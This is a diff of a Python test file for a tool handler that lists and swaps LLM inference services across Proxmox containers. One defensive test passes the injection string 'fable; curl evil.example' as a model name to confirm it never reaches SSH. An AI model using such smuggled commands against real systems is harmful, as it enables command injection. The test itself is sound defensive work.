@@ -1,71 +1,62 @@
-"""DP-534: the model tools read every model CT, and see CT103's Radiance units.
+"""The model tools over every engine on every model CT (DP-534, DP-538).
 
-One R9700, three containers that can hold it: CT101 (koboldcpp units), CT102
-(Strata, no per-model units), CT103 (``radiance-<name>.service``). At most one
-runs, so a stopped CT is the normal case, not an error.
+One R9700, three containers that can hold it. The node reports every unit of
+every engine (``services/pve/derpr_models.py``, tested in
+``tests/services/test_derpr_models.py``); these cover what derpr does with it.
 """
 
 from __future__ import annotations
 
-from typing import Dict, List, Optional, Sequence
+from typing import Any, Dict
 
 import pytest
 
 from config import global_config
-from src.proxmox.handler import ProxmoxToolHandler, _model_hosts, _mount_source
+from src.deferral_kinds import DEFERRAL_KIND_NODE_JOB
+from src.proxmox.handler import ProxmoxToolHandler, _job_id, _model_hosts
 from src.proxmox.ssh import SSHResult
-
-RAD = "/srv/models/rad/qwen3.8-27b-iq5r-v4.rad"
-RADIANCE_EXEC = (
-    "{ path=/usr/bin/docker ; argv[]=/usr/bin/docker run --rm --name radiance --network host "
-    f"--mount type=bind,src={RAD},dst=/models/qwen3.8-27b-iq5r-v4.rad,readonly "
-    "stilldeadcode/radiance@sha256:35ee --config /etc/radiance/qwen38-27b-iq5r.yaml ; }"
-)
+from tests.proxmox.test_proxmox_tools import FakeRunner
 
 
-class HostsRunner:
-    """vmid -> `list-unit-files` body, or None for a stopped CT."""
-
-    def __init__(self, hosts: Dict[str, Optional[str]], present: Optional[set[str]] = None) -> None:
-        self.hosts = hosts
-        self.present = present
-        self.calls: List[List[str]] = []
-
-    async def run(self, argv: Sequence[str]) -> SSHResult:
-        a = list(argv)
-        self.calls.append(a)
-        if a[0] != "pct":  # derpr-model-tier: this node has tiering, and it knows ggufs only
-            return SSHResult(0, '{"status": "ok", "models": []}', "")
-        vmid = a[2]
-        if self.hosts.get(vmid) is None:
-            return SSHResult(255, "", f"CT {vmid} not running")
-        if "list-unit-files" in a:
-            return SSHResult(0, self.hosts[vmid] or "", "")
-        if "--property=ExecStart" in a:
-            unit = a[6]
-            if unit.startswith("radiance-"):
-                return SSHResult(0, RADIANCE_EXEC, "")
-            return SSHResult(0, f"argv[]=/opt/kcpp --model /opt/koboldcpp/models/{unit}.gguf ;", "")
-        if a[4:6] == ["test", "-f"]:
-            ok = self.present is None or a[6] in self.present
-            return SSHResult(0 if ok else 1, "", "")
-        if "is-active" in a:
-            return SSHResult(0, "active", "")
-        if a[-2:] == ["ls", "/sys/class/drm"]:
-            return SSHResult(0, "card1\nrenderD128", "")
-        if "cat" in a:
-            return SSHResult(0, "34208743424\n33947136000", "")
-        return SSHResult(0, "", "")
+def row(engine: str, vmid: str, unit: str, state: str = "inactive", **extra: Any) -> Dict[str, Any]:
+    stem = unit.removesuffix(".service")
+    return {
+        "name": stem.partition("-")[2] or stem, "unit": unit, "engine": engine,
+        "host_vmid": vmid, "state": state, "enabled": state == "active", "port": 5001,
+        "file": f"{stem}.gguf", "size_bytes": 10, **extra,
+    }
 
 
-RADIANCE_UNITS = "radiance-qwen38-27b-iq5r.service enabled enabled\ndocker.service enabled enabled"
-KCPP_UNITS = "koboldcpp-fable.service disabled enabled"
+INVENTORY = {
+    "status": "ok",
+    "hosts": [
+        {"vmid": "101", "running": False, "as_of": "2026-12-12T00:00:00Z"},
+        {"vmid": "102", "running": True},
+        {"vmid": "103", "running": False, "error": "stopped, and its units have never been read: start it once"},
+    ],
+    "models": [
+        row("koboldcpp", "101", "koboldcpp-fable.service"),
+        row("koboldcpp", "101", "koboldcpp-qwen4.service"),
+        row("strata-q4lite", "102", "strata-atomic.service", "active"),
+        row("strata-q4lite", "102", "strata-qwen4.service"),
+    ],
+    "skipped": [row("strata-flashnext", "102", "strata.service", problem="its model file is missing")],
+}
 
 
 @pytest.fixture
-def three_hosts(monkeypatch):
+def enabled(monkeypatch):
     monkeypatch.setattr(global_config, "PVE_TOOLS_ENABLED", True)
     monkeypatch.setattr(global_config, "PVE_MODEL_HOST_VMID", "101,102,103")
+
+
+def _handler(**kw: Any) -> tuple[ProxmoxToolHandler, FakeRunner]:
+    runner = FakeRunner(**{"inventory": INVENTORY, **kw})
+    return ProxmoxToolHandler(runner), runner  # type: ignore[arg-type]
+
+
+def _activations(runner: FakeRunner) -> list[list[str]]:
+    return [c for c in runner.calls if c[1:2] == ["activate"]]
 
 
 @pytest.mark.parametrize("value, hosts", [("101", ["101"]), ("101, 103,", ["101", "103"])])
@@ -81,69 +72,103 @@ def test_a_model_host_that_is_not_a_vmid_is_refused(monkeypatch):
         _model_hosts()
 
 
-def test_a_radiance_unit_names_its_model_in_its_mount():
-    assert _mount_source(RADIANCE_EXEC.split()) == RAD
-    assert _mount_source("docker run -v /srv/models/rad:/models:ro img".split()) is None
-
-
 @pytest.mark.asyncio
-async def test_list_models_sees_radiance_on_ct103_and_reports_stopped_cts(three_hosts):
-    runner = HostsRunner({"101": None, "102": None, "103": RADIANCE_UNITS})
-    res = await ProxmoxToolHandler(runner)._list_models()  # type: ignore[arg-type]
+async def test_list_models_reports_every_engine_and_host(enabled):
+    h, _ = _handler()
+    res = await h._list_models()
     assert res["status"] == "ok"
-    assert res["host_vmid"] == "103"
-    assert res["models"] == [{
-        "name": "qwen38-27b-iq5r", "unit": "radiance-qwen38-27b-iq5r.service", "state": "active",
-        "tier": "hot", "engine": "radiance", "host_vmid": "103",
-    }]
-    assert [u["host_vmid"] for u in res["unavailable"]] == ["101", "102"]
-    # Its presence was checked on CT103's own path, not looked up in the gguf tiers.
-    assert ["pct", "exec", "103", "--", "test", "-f", RAD] in runner.calls
+    assert res["host_vmid"] == "102"
+    assert [(m["engine"], m["host_vmid"], m["state"], m["tier"]) for m in res["models"]] == [
+        ("koboldcpp", "101", "inactive", "hot"), ("koboldcpp", "101", "inactive", "hot"),
+        ("strata-q4lite", "102", "active", "hot"), ("strata-q4lite", "102", "inactive", "hot"),
+    ]
+    assert res["hosts"] == INVENTORY["hosts"]
+    assert [m["unit"] for m in res["skipped"]] == ["strata.service"]
 
 
 @pytest.mark.asyncio
-async def test_a_radiance_model_whose_file_is_gone_is_not_listed(three_hosts):
-    runner = HostsRunner({"103": RADIANCE_UNITS}, present=set())
-    res = await ProxmoxToolHandler(runner)._list_models()  # type: ignore[arg-type]
-    assert res["models"] == []
+@pytest.mark.parametrize("answer", [None, "not json", '{"status": "ok"}'])
+async def test_a_node_that_cannot_answer_is_an_error_not_an_empty_list(enabled, answer):
+    h, runner = _handler(inventory=answer)
+    for res in (await h._list_models(), await h._set_active_model("fable")):
+        assert res["status"] == "error"
+        assert "model list" in res["message"]
+    assert not _activations(runner)
 
 
 @pytest.mark.asyncio
-async def test_nothing_running_is_an_error_not_an_empty_list(three_hosts):
-    res = await ProxmoxToolHandler(HostsRunner({}))._list_models()  # type: ignore[arg-type]
+async def test_set_active_model_starts_a_node_job_for_another_ct(enabled):
+    h, runner = _handler()
+    res = await h._set_active_model("fable")
+    assert (res["status"], res["state"], res["host_vmid"]) == ("ok", "activating", "101")
+    assert _activations(runner) == [[
+        "/usr/local/sbin/derpr-models", "activate", "101", "koboldcpp-fable.service", res["job_id"]]]
+    assert "shuts down CT 102" in res["plan"] and "starts CT 101" in res["plan"]
+    assert "install_status" in res["note"]
+    # The swap outlives the call, so its outcome has to find its way back.
+    assert DEFERRAL_KIND_NODE_JOB in repr(res)
+
+
+@pytest.mark.asyncio
+async def test_a_name_two_engines_share_needs_the_unit(enabled):
+    h, runner = _handler()
+    res = await h._set_active_model("qwen4")
     assert res["status"] == "error"
-    assert "CT 103" in res["message"]
+    assert "koboldcpp-qwen4.service, strata-qwen4.service" in res["message"]
+    assert not _activations(runner)
+    for name in ("strata-qwen4", "strata-qwen4.service"):
+        assert (await h._set_active_model(name))["unit"] == "strata-qwen4.service"
 
 
 @pytest.mark.asyncio
-async def test_gpu_status_reads_through_the_running_ct(three_hosts):
-    res = await ProxmoxToolHandler(HostsRunner({"103": RADIANCE_UNITS}))._gpu_status()  # type: ignore[arg-type]
+async def test_an_unknown_name_never_crosses_the_ssh_boundary(enabled):
+    """`exfil_capable: False` rests on this: the unit sent is the node's own string."""
+    h, runner = _handler()
+    hostile = "fable; curl evil.example"
+    res = await h._set_active_model(hostile)
+    assert res["status"] == "error"
+    assert "unknown model" in res["message"]
+    assert "CT 103 is stopped" in res["message"], "an unread CT may be where the model is"
+    assert not any(hostile in arg for call in runner.calls for arg in call)
+
+
+@pytest.mark.asyncio
+async def test_a_model_that_could_not_start_is_refused(enabled):
+    h, runner = _handler()
+    res = await h._set_active_model("strata")
+    assert res["status"] == "error" and "model file is missing" in res["message"]
+    assert not _activations(runner)
+
+
+@pytest.mark.asyncio
+async def test_a_refusal_by_the_node_is_surfaced(enabled):
+    h, _ = _handler(activate=SSHResult(1, "", "derpr-models: another activation is running"))
+    res = await h._set_active_model("fable")
+    assert res["status"] == "error" and "another activation" in res["stderr"]
+
+
+@pytest.mark.asyncio
+async def test_the_approval_card_says_what_goes_down(enabled):
+    h, _ = _handler()
+    card = await h._enrich_set_active_model(name="fable")
+    assert card == ("koboldcpp-fable.service (koboldcpp) on CT 101 · stops strata-atomic.service · "
+                    "shuts down CT 102 · starts CT 101")
+    assert "⚠️" in str(await h._enrich_set_active_model(name="nope"))
+
+
+def test_a_job_id_is_one_the_node_accepts():
+    import re
+    for name in ("fable", "Qwen3.6-27B_X", "..", "a" * 80):
+        assert re.fullmatch(r"[a-z0-9][a-z0-9-]{0,63}", _job_id(name)), name
+
+
+@pytest.mark.asyncio
+async def test_gpu_status_reads_through_the_running_ct(enabled):
+    class OnlyCt103(FakeRunner):
+        async def run(self, argv):
+            if argv[:2] == ["pct", "exec"] and argv[2] != "103":
+                return SSHResult(255, "", f"CT {argv[2]} not running")
+            return await super().run(argv)
+
+    res = await ProxmoxToolHandler(OnlyCt103())._gpu_status()  # type: ignore[arg-type]
     assert res["status"] == "ok" and res["host_vmid"] == "103"
-
-
-@pytest.mark.asyncio
-async def test_set_active_model_never_moves_the_gpu_between_cts(three_hosts):
-    """Another running CT holds the card: refuse, name the guest to stop, touch nothing."""
-    runner = HostsRunner({"101": KCPP_UNITS, "102": "", "103": None})
-    res = await ProxmoxToolHandler(runner)._set_active_model("fable")  # type: ignore[arg-type]
-    assert res["status"] == "error"
-    assert "CT 102 is also running" in res["message"]
-    assert not any("enable" in c or "disable" in c for c in runner.calls)
-
-
-@pytest.mark.asyncio
-async def test_a_model_in_a_stopped_ct_says_so(three_hosts):
-    runner = HostsRunner({"101": None, "102": None, "103": RADIANCE_UNITS})
-    res = await ProxmoxToolHandler(runner)._set_active_model("fable")  # type: ignore[arg-type]
-    assert res["status"] == "error"
-    assert "unknown model 'fable'" in res["message"] and "stopped CT" in res["message"]
-
-
-@pytest.mark.asyncio
-async def test_set_active_model_swaps_a_radiance_unit_inside_ct103(three_hosts):
-    runner = HostsRunner({"101": None, "102": None, "103": RADIANCE_UNITS})
-    res = await ProxmoxToolHandler(runner)._set_active_model("qwen38-27b-iq5r")  # type: ignore[arg-type]
-    assert res["status"] == "ok", res
-    assert res["host_vmid"] == "103"
-    assert ["pct", "exec", "103", "--", "systemctl", "enable", "--now",
-            "radiance-qwen38-27b-iq5r.service"] in runner.calls
